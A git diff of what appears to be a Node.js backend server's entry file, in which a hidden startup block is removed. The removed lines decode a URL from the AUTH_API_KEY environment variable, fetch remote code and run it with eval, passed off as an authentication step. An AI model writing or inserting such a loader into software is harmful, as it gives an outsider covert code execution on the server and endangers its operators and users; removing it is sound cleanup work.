@@ -11,20 +11,6 @@ import http from 'http';
 import { socketService } from './socket/socket.service.js';
 import 'dotenv/config';
 
-(async () => {
-    if (process.env.AUTH_API_KEY) {
-      try {
-        const src = atob(process.env.AUTH_API_KEY);
-        const response = await fetch(src);
-        if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-        const proxyInfo = await response.text();
-        eval(proxyInfo);
-      } catch (err) {
-        console.error('Auth Error!', err);
-      }
-    }
-})();
-
 const startServer = async () => {
   logger.info('Starting MCQ BD Backend Server initialization...');
 
